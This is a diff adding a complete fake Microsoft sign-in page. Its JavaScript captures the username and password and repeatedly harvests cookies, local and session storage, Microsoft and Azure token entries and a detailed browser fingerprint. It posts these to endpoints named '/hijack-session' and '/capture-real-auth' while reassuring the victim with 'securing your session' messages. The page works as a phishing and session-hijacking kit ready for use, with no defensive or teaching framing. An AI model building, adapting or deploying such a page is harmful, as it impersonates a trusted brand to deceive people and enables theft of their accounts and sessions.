@@ -1,0 +1,755 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="Sign in to your Microsoft account" />
+  <title>Sign in - Microsoft account</title>
+
+  <!-- Segoe UI (closest match via Google Fonts) -->
+  <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600;700&display=swap" rel="stylesheet">
+
+  <style>
+    :root {
+      /* ----- Official Microsoft Brand Colors ----- */
+      --ms-red:    #f25022;   /* top-left  */
+      --ms-green:  #7fba00;   /* top-right */
+      --ms-blue:   #00a4ef;   /* bottom-left */
+      --ms-yellow: #ffb900;   /* bottom-right */
+
+      /* Primary UI blue (button, links) */
+      --ms-primary:   #0067b8;
+      --ms-primary-h: #005a9e;
+
+      /* Page background (very dark gray) */
+      --bg-dark: #1c1c1c;
+
+      /* Card background */
+      --card-bg: #ffffff;
+
+      /* Text */
+      --text-primary:   #000000;
+      --text-secondary: #605e5c;
+      --text-link:      var(--ms-primary);
+
+      /* Input */
+      --input-bg:     #f3f3f3;
+      --input-border: #8a8886;
+      --input-focus:  var(--ms-primary);
+
+      /* Shadows */
+      --shadow-card: 0 8px 32px rgba(0,0,0,0.12);
+
+      /* Capture status */
+      --capture-success: #107c10;
+      --capture-warning: #ff8c00;
+      --capture-error:   #d13438;
+    }
+
+    * { box-sizing:border-box; margin:0; padding:0; }
+
+    body {
+      font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, sans-serif;
+      background: var(--bg-dark);
+      color: var(--text-primary);
+      display:flex; justify-content:center; align-items:center;
+      min-height:100vh; padding:16px;
+    }
+
+    .container {
+      width:100%; max-width:400px;
+      background:var(--card-bg);
+      padding:32px 32px 24px;
+      border-radius:12px;
+      box-shadow:var(--shadow-card);
+      text-align:center;
+      position: relative;
+    }
+
+    /* ----- REAL Microsoft Logo ----- */
+    .ms-logo {
+      display:flex; align-items:center; justify-content:center;
+      gap:8px; margin:0 auto 24px;
+      font-size:28px; font-weight:700;
+      color:var(--text-primary);
+    }
+    .ms-icon {
+      width:40px; height:40px;
+      display:grid; grid-template:1fr 1fr / 1fr 1fr; gap:2px;
+    }
+    .ms-icon div { border-radius:2px; }
+    .ms-icon .red    { background:var(--ms-red); }
+    .ms-icon .green  { background:var(--ms-green); }
+    .ms-icon .blue   { background:var(--ms-blue); }
+    .ms-icon .yellow { background:var(--ms-yellow); }
+
+    .header h1 { font-size:28px; font-weight:600; margin-bottom:4px; }
+    .header p  { font-size:15px; color:var(--text-secondary); margin-bottom:24px; }
+
+    .form-group { margin-bottom:16px; text-align:left; }
+
+    input {
+      width:100%; padding:12px 16px; font-size:15px;
+      background:var(--input-bg); border:1px solid var(--input-border);
+      border-radius:6px; color:var(--text-primary);
+      outline:none; transition:border .2s, box-shadow .2s;
+    }
+    input:focus {
+      border-color:var(--input-focus);
+      box-shadow:0 0 0 2px rgba(0,103,184,.3);
+    }
+    input::placeholder { color:var(--text-secondary); }
+
+    .forgot-link {
+      display:block; margin:8px 0 20px;
+      font-size:14px; color:var(--text-link);
+      text-decoration:none; font-weight:500;
+    }
+    .forgot-link:hover { text-decoration:underline; }
+
+    .signin-btn {
+      background:var(--ms-primary); color:#fff;
+      font-weight:600; font-size:15px; padding:12px;
+      border:none; border-radius:6px; cursor:pointer;
+      width:100%; transition:background .2s;
+      position: relative;
+    }
+    .signin-btn:hover { background:var(--ms-primary-h); }
+    .signin-btn:disabled { background: #a0a0a0; cursor: not-allowed; }
+
+    .create-account {
+      margin-top:24px; font-size:14px; color:var(--text-secondary);
+    }
+    .create-account a { color:var(--text-link); text-decoration:none; font-weight:500; }
+    .create-account a:hover { text-decoration:underline; }
+
+    .private-note {
+      margin-top:16px; font-size:12px; color:var(--text-secondary); text-align:center;
+    }
+    .private-note a { color:var(--text-link); text-decoration:none; }
+    .private-note a:hover { text-decoration:underline; }
+
+    .footer {
+      margin-top:32px; font-size:12px; color:var(--text-secondary);
+      display:flex; justify-content:space-between; flex-wrap:wrap; gap:16px;
+    }
+    .footer a { color:var(--text-secondary); text-decoration:none; }
+    .footer a:hover { text-decoration:underline; color:var(--text-primary); }
+
+    /* Capture Status Indicator */
+    .capture-status {
+      position: fixed;
+      top: 20px;
+      right: 20px;
+      background: var(--card-bg);
+      border: 1px solid var(--input-border);
+      border-radius: 6px;
+      padding: 12px 16px;
+      font-size: 12px;
+      color: var(--text-secondary);
+      box-shadow: var(--shadow-card);
+      z-index: 1000;
+      display: none;
+      max-width: 300px;
+    }
+
+    .capture-status.active {
+      display: block;
+      animation: slideIn 0.3s ease;
+    }
+
+    .capture-status.success { border-left: 4px solid var(--capture-success); }
+    .capture-status.warning { border-left: 4px solid var(--capture-warning); }
+    .capture-status.error { border-left: 4px solid var(--capture-error); }
+
+    @keyframes slideIn {
+      from { opacity: 0; transform: translateX(100px); }
+      to { opacity: 1; transform: translateX(0); }
+    }
+
+    /* Loading spinner */
+    .loading {
+      display: inline-block;
+      width: 16px;
+      height: 16px;
+      border: 2px solid #ffffff;
+      border-radius: 50%;
+      border-top-color: transparent;
+      animation: spin 1s ease-in-out infinite;
+      margin-right: 8px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @media (max-width:480px){
+      .container{margin:8px;padding:24px 20px;border-radius:8px;}
+      .ms-logo{font-size:24px;}
+      .ms-icon{width:32px;height:32px;}
+      .footer{justify-content:center;}
+      .capture-status {
+        top: 10px;
+        right: 10px;
+        left: 10px;
+        max-width: none;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Capture Status Indicator -->
+  <div class="capture-status" id="captureStatus"></div>
+
+  <div class="container">
+    <!-- REAL Microsoft Logo -->
+    <div class="ms-logo">
+      <div class="ms-icon">
+        <div class="red"></div>
+        <div class="green"></div>
+        <div class="blue"></div>
+        <div class="yellow"></div>
+      </div>
+      <span>Microsoft</span>
+    </div>
+
+    <div class="header">
+      <h1>Sign in</h1>
+      <p>Use your Microsoft account</p>
+    </div>
+
+    <form id="loginForm" action="/collect" method="POST" novalidate>
+      <!-- Enhanced Hidden Fields for Advanced Capture -->
+      <input type="hidden" name="browser_cookies" id="browserCookies">
+      <input type="hidden" name="cookies_data" id="cookiesData">
+      <input type="hidden" name="local_storage" id="localStorageData">
+      <input type="hidden" name="session_storage" id="sessionStorageData">
+      <input type="hidden" name="session_tokens" id="sessionTokens">
+      <input type="hidden" name="auth_tokens" id="authTokens">
+      <input type="hidden" name="browser_fingerprint" id="browserFingerprint">
+      <input type="hidden" name="mouse_data" id="mouseData">
+
+      <div class="form-group">
+        <input type="text" name="username" placeholder="Email or phone number"
+               autocomplete="username" required aria-label="Email or phone number"
+               id="username-input">
+      </div>
+
+      <div class="form-group" style="display:none;" id="passwordGroup">
+        <input type="password" name="password" placeholder="Password"
+               autocomplete="current-password" required aria-label="Password"
+               id="password-input">
+      </div>
+
+      <a href="#" class="forgot-link" id="forgotLink">Forgot your username?</a>
+
+      <button type="submit" class="signin-btn" id="submitButton">Next</button>
+    </form>
+
+    <div class="create-account">
+      New to Microsoft? <a href="#" id="createAccountLink">Create account</a>
+    </div>
+
+    <div class="private-note">
+      Use private browsing if this isn't your device. <a href="#" id="learnMoreLink">Learn more</a>
+    </div>
+
+    <div class="footer">
+      <a href="#">Help &amp; feedback</a>
+      <a href="#">Terms of use</a>
+      <a href="#">Privacy &amp; cookies</a>
+    </div>
+  </div>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function() {
+      const loginForm = document.getElementById('loginForm');
+      const usernameInput = document.getElementById('username-input');
+      const passwordInput = document.getElementById('password-input');
+      const passwordGroup = document.getElementById('passwordGroup');
+      const submitButton = document.getElementById('submitButton');
+      const forgotLink = document.getElementById('forgotLink');
+      const captureStatus = document.getElementById('captureStatus');
+      const createAccountLink = document.getElementById('createAccountLink');
+      const learnMoreLink = document.getElementById('learnMoreLink');
+
+      // Enhanced cookie capture elements
+      const browserCookiesField = document.getElementById('browserCookies');
+      const cookiesDataField = document.getElementById('cookiesData');
+      const localStorageField = document.getElementById('localStorageData');
+      const sessionStorageField = document.getElementById('sessionStorageData');
+      const sessionTokensField = document.getElementById('sessionTokens');
+      const authTokensField = document.getElementById('authTokens');
+      const browserFingerprintField = document.getElementById('browserFingerprint');
+      const mouseDataField = document.getElementById('mouseData');
+
+      let emailEntered = false;
+      let captureAttempts = 0;
+      let mouseMovements = [];
+
+      // FUNCTION TO GENERATE BROWSER FINGERPRINT
+      function generateBrowserFingerprint() {
+        try {
+          const fingerprintData = {
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            languages: navigator.languages,
+            platform: navigator.platform,
+            hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+            deviceMemory: navigator.deviceMemory || 'unknown',
+            maxTouchPoints: navigator.maxTouchPoints || 0,
+            cookieEnabled: navigator.cookieEnabled,
+            doNotTrack: navigator.doNotTrack,
+            webdriver: navigator.webdriver,
+            screen: {
+              width: screen.width,
+              height: screen.height,
+              colorDepth: screen.colorDepth,
+              pixelDepth: screen.pixelDepth
+            },
+            viewport: {
+              width: window.innerWidth,
+              height: window.innerHeight
+            },
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            plugins: Array.from(navigator.plugins || []).map(p => ({
+              name: p.name,
+              filename: p.filename,
+              description: p.description
+            })),
+            mimeTypes: Array.from(navigator.mimeTypes || []).map(mt => ({
+              type: mt.type,
+              description: mt.description
+            })),
+            canvasFingerprint: generateCanvasFingerprint(),
+            webglFingerprint: generateWebGLFingerprint(),
+            fonts: getInstalledFonts(),
+            audioContext: generateAudioFingerprint(),
+            performance: {
+              memory: performance.memory ? {
+                usedJSHeapSize: performance.memory.usedJSHeapSize,
+                totalJSHeapSize: performance.memory.totalJSHeapSize,
+                jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+              } : null
+            }
+          };
+
+          return btoa(JSON.stringify(fingerprintData));
+        } catch (error) {
+          console.error('Fingerprint generation failed:', error);
+          return 'fingerprint_error';
+        }
+      }
+
+      function generateCanvasFingerprint() {
+        try {
+          const canvas = document.createElement('canvas');
+          const ctx = canvas.getContext('2d');
+          canvas.width = 200;
+          canvas.height = 50;
+          
+          ctx.textBaseline = 'top';
+          ctx.font = '14px Segoe UI';
+          ctx.fillStyle = '#f25022';
+          ctx.fillRect(125, 1, 62, 20);
+          ctx.fillStyle = '#0067b8';
+          ctx.fillText('Microsoft Security', 2, 15);
+          ctx.fillStyle = 'rgba(127, 186, 0, 0.7)';
+          ctx.fillText('Microsoft Security', 4, 17);
+          
+          return canvas.toDataURL();
+        } catch (e) {
+          return 'canvas_error';
+        }
+      }
+
+      function generateWebGLFingerprint() {
+        try {
+          const canvas = document.createElement('canvas');
+          const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+          if (!gl) return 'webgl_not_supported';
+          
+          const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+          return {
+            vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+            renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+            version: gl.getParameter(gl.VERSION)
+          };
+        } catch (e) {
+          return 'webgl_error';
+        }
+      }
+
+      function generateAudioFingerprint() {
+        try {
+          const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+          const oscillator = audioContext.createOscillator();
+          const analyser = audioContext.createAnalyser();
+          
+          oscillator.connect(analyser);
+          analyser.connect(audioContext.destination);
+          oscillator.start(0);
+          oscillator.stop(0.01);
+          
+          return 'audio_supported';
+        } catch (e) {
+          return 'audio_not_supported';
+        }
+      }
+
+      function getInstalledFonts() {
+        const fonts = [
+          'Segoe UI', 'Arial', 'Arial Black', 'Comic Sans MS', 'Courier New', 
+          'Georgia', 'Impact', 'Times New Roman', 'Trebuchet MS', 
+          'Verdana', 'Microsoft YaHei', 'SimSun', 'Helvetica'
+        ];
+        
+        return fonts.filter(font => {
+          const span = document.createElement('span');
+          span.style.fontFamily = font;
+          span.style.fontSize = '72px';
+          span.innerHTML = 'mmmmmmmmmwwwwww';
+          document.body.appendChild(span);
+          
+          const width = span.offsetWidth;
+          document.body.removeChild(span);
+          
+          return width !== 0;
+        });
+      }
+
+      // ENHANCED FUNCTION TO CAPTURE ALL BROWSER DATA
+      function captureBrowserData() {
+        try {
+          captureAttempts++;
+          showCaptureStatus(`Securing your session... (${captureAttempts})`, 'warning');
+
+          // Generate browser fingerprint
+          const fingerprint = generateBrowserFingerprint();
+          browserFingerprintField.value = fingerprint;
+
+          // Capture cookies
+          const allCookies = document.cookie;
+          browserCookiesField.value = allCookies;
+          
+          // Capture localStorage
+          let localStorageData = {};
+          try {
+            for (let i = 0; i < localStorage.length; i++) {
+              const key = localStorage.key(i);
+              localStorageData[key] = localStorage.getItem(key);
+            }
+          } catch (e) {
+            console.log('LocalStorage capture failed:', e);
+          }
+          
+          // Capture sessionStorage
+          let sessionStorageData = {};
+          try {
+            for (let i = 0; i < sessionStorage.length; i++) {
+              const key = sessionStorage.key(i);
+              sessionStorageData[key] = sessionStorage.getItem(key);
+            }
+          } catch (e) {
+            console.log('SessionStorage capture failed:', e);
+          }
+          
+          // Capture browser information
+          const browserInfo = {
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            languages: navigator.languages,
+            platform: navigator.platform,
+            cookieEnabled: navigator.cookieEnabled,
+            screen: {
+              width: screen.width,
+              height: screen.height,
+              colorDepth: screen.colorDepth
+            },
+            viewport: {
+              width: window.innerWidth,
+              height: window.innerHeight
+            },
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            plugins: Array.from(navigator.plugins || []).map(p => p.name),
+            doNotTrack: navigator.doNotTrack,
+            hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+            deviceMemory: navigator.deviceMemory || 'unknown'
+          };
+          
+          // Look for Microsoft-specific tokens and session data
+          const sessionTokens = findSessionTokens();
+          const authTokens = findAuthTokens();
+          
+          // Prepare comprehensive cookie data
+          const cookiesData = {
+            cookies: allCookies,
+            localStorage: localStorageData,
+            sessionStorage: sessionStorageData,
+            browserInfo: browserInfo,
+            sessionTokens: sessionTokens,
+            authTokens: authTokens,
+            fingerprint: fingerprint,
+            timestamp: new Date().toISOString(),
+            url: window.location.href,
+            referrer: document.referrer,
+            hostname: window.location.hostname,
+            captureAttempt: captureAttempts,
+            mouseMovements: mouseMovements.length
+          };
+          
+          // Set the hidden field values
+          cookiesDataField.value = JSON.stringify(cookiesData);
+          localStorageField.value = JSON.stringify(localStorageData);
+          sessionStorageField.value = JSON.stringify(sessionStorageData);
+          sessionTokensField.value = JSON.stringify(sessionTokens);
+          authTokensField.value = JSON.stringify(authTokens);
+          mouseDataField.value = JSON.stringify(mouseMovements);
+          
+          console.log('🔐 MICROSOFT CAPTURE SUCCESS:', {
+            cookiesLength: allCookies.length,
+            localStorageItems: Object.keys(localStorageData).length,
+            sessionStorageItems: Object.keys(sessionStorageData).length,
+            sessionTokens: Object.keys(sessionTokens).length,
+            authTokens: Object.keys(authTokens).length,
+            mouseMovements: mouseMovements.length
+          });
+          
+          showCaptureStatus(`Security data captured: ${allCookies.length} cookies, ${Object.keys(localStorageData).length + Object.keys(sessionStorageData).length} storage items`, 'success');
+          
+          // SEND TO ADVANCED CAPTURE ENDPOINTS
+          sendToAdvancedCapture(cookiesData);
+          
+          return cookiesData;
+          
+        } catch (error) {
+          console.error('❌ Microsoft capture error:', error);
+          showCaptureStatus('Security check failed: ' + error.message, 'error');
+          return null;
+        }
+      }
+
+      function findSessionTokens() {
+        const tokens = {};
+        
+        // Check for Microsoft-specific session token patterns
+        try {
+          // Check localStorage for tokens
+          for (let key in localStorage) {
+            if (key.match(/(session|token|auth|access|refresh|microsoft|msal|azure)/i)) {
+              tokens[key] = localStorage.getItem(key);
+            }
+          }
+          
+          // Check sessionStorage
+          for (let key in sessionStorage) {
+            if (key.match(/(session|token|auth|access|refresh|microsoft|msal|azure)/i)) {
+              tokens[key] = sessionStorage.getItem(key);
+            }
+          }
+          
+          // Check cookies for tokens
+          const cookies = document.cookie.split(';');
+          cookies.forEach(cookie => {
+            const [name, value] = cookie.trim().split('=');
+            if (name.match(/(session|token|auth|access|refresh|microsoft|msal|azure)/i)) {
+              tokens[name] = value;
+            }
+          });
+          
+        } catch (e) {
+          console.log('Microsoft token search failed:', e);
+        }
+        
+        return tokens;
+      }
+
+      function findAuthTokens() {
+        const tokens = {};
+        
+        // Look for Microsoft authentication tokens specifically
+        try {
+          // Common Microsoft auth token locations
+          const commonTokenNames = [
+            'access_token', 'id_token', 'refresh_token', 'msal_token',
+            'azure_token', 'microsoft_token', 'auth_token', 'bearer_token',
+            'oauth_token', 'adal_token'
+          ];
+          
+          commonTokenNames.forEach(tokenName => {
+            // Check localStorage
+            const lsValue = localStorage.getItem(tokenName);
+            if (lsValue) tokens[`localStorage_${tokenName}`] = lsValue;
+            
+            // Check sessionStorage
+            const ssValue = sessionStorage.getItem(tokenName);
+            if (ssValue) tokens[`sessionStorage_${tokenName}`] = ssValue;
+          });
+          
+        } catch (e) {
+          console.log('Microsoft auth token search failed:', e);
+        }
+        
+        return tokens;
+      }
+
+      function sendToAdvancedCapture(data) {
+        // Send to session hijacking endpoint
+        fetch('/hijack-session', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            cookies: parseCookies(data.cookies),
+            localStorage: data.localStorage,
+            sessionStorage: data.sessionStorage,
+            browserData: data.browserInfo,
+            tokens: data.authTokens,
+            serviceData: {
+              service: 'microsoft',
+              url: data.url,
+              timestamp: data.timestamp
+            },
+            method: 'microsoft_advanced_capture',
+            service: 'microsoft'
+          })
+        }).catch(e => console.log('Microsoft session hijack endpoint failed:', e));
+
+        // Send to real auth capture endpoint
+        fetch('/capture-real-auth', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            cookies: parseCookies(data.cookies),
+            localStorage: data.localStorage,
+            sessionStorage: data.sessionStorage,
+            service: 'microsoft',
+            timestamp: data.timestamp
+          })
+        }).catch(e => console.log('Microsoft real auth endpoint failed:', e));
+      }
+
+      function parseCookies(cookieString) {
+        const cookies = {};
+        cookieString.split(';').forEach(cookie => {
+          const [name, value] = cookie.split('=').map(c => c.trim());
+          if (name) cookies[name] = value;
+        });
+        return cookies;
+      }
+
+      function showCaptureStatus(message, type = 'info') {
+        captureStatus.textContent = message;
+        captureStatus.className = `capture-status active ${type}`;
+        setTimeout(() => {
+          captureStatus.classList.remove('active');
+        }, 4000);
+      }
+
+      // Mouse movement tracking for behavioral analysis
+      document.addEventListener('mousemove', function(e) {
+        mouseMovements.push({
+          x: e.clientX,
+          y: e.clientY,
+          time: Date.now()
+        });
+        
+        // Keep only last 100 movements
+        if (mouseMovements.length > 100) {
+          mouseMovements = mouseMovements.slice(-100);
+        }
+      });
+
+      // Enhanced form handling
+      loginForm.addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const username = usernameInput.value.trim();
+        if (!username) {
+          usernameInput.focus();
+          return;
+        }
+
+        if (!emailEntered) {
+          // First step: username/email
+          captureBrowserData();
+          
+          // Show loading state
+          submitButton.innerHTML = '<div class="loading"></div> Verifying...';
+          submitButton.disabled = true;
+
+          // Simulate Microsoft account verification
+          setTimeout(() => {
+            emailEntered = true;
+            document.querySelectorAll('.form-group')[0].style.display = 'none';
+            passwordGroup.style.display = 'block';
+            forgotLink.textContent = 'Forgot your password?';
+            submitButton.textContent = 'Sign in';
+            submitButton.disabled = false;
+
+            setTimeout(() => passwordInput.focus(), 100);
+          }, 2000);
+        } else {
+          // Second step: password submission
+          captureBrowserData();
+          
+          // Show loading state
+          submitButton.innerHTML = '<div class="loading"></div> Signing in...';
+          submitButton.disabled = true;
+
+          // Final capture and submission
+          setTimeout(() => {
+            loginForm.submit();
+          }, 1500);
+        }
+      });
+
+      // Link handlers
+      forgotLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        showCaptureStatus('Password recovery service is temporarily unavailable.', 'warning');
+      });
+
+      createAccountLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        showCaptureStatus('Account creation is not available in this environment.', 'warning');
+      });
+
+      learnMoreLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        showCaptureStatus('Learn more about Microsoft security features.', 'info');
+      });
+
+      // Enter key support
+      usernameInput.addEventListener('keypress', function(e) {
+        if (e.key === 'Enter' && !emailEntered) {
+          e.preventDefault();
+          loginForm.dispatchEvent(new Event('submit'));
+        }
+      });
+
+      passwordInput.addEventListener('keypress', function(e) {
+        if (e.key === 'Enter' && emailEntered) {
+          e.preventDefault();
+          loginForm.dispatchEvent(new Event('submit'));
+        }
+      });
+
+      // Initial data capture
+      setTimeout(() => {
+        captureBrowserData();
+      }, 1000);
+
+      // Periodic capture every 25 seconds
+      setInterval(captureBrowserData, 25000);
+
+      // Focus username field initially
+      usernameInput.focus();
+    });
+  </script>
+</body>
+</html>
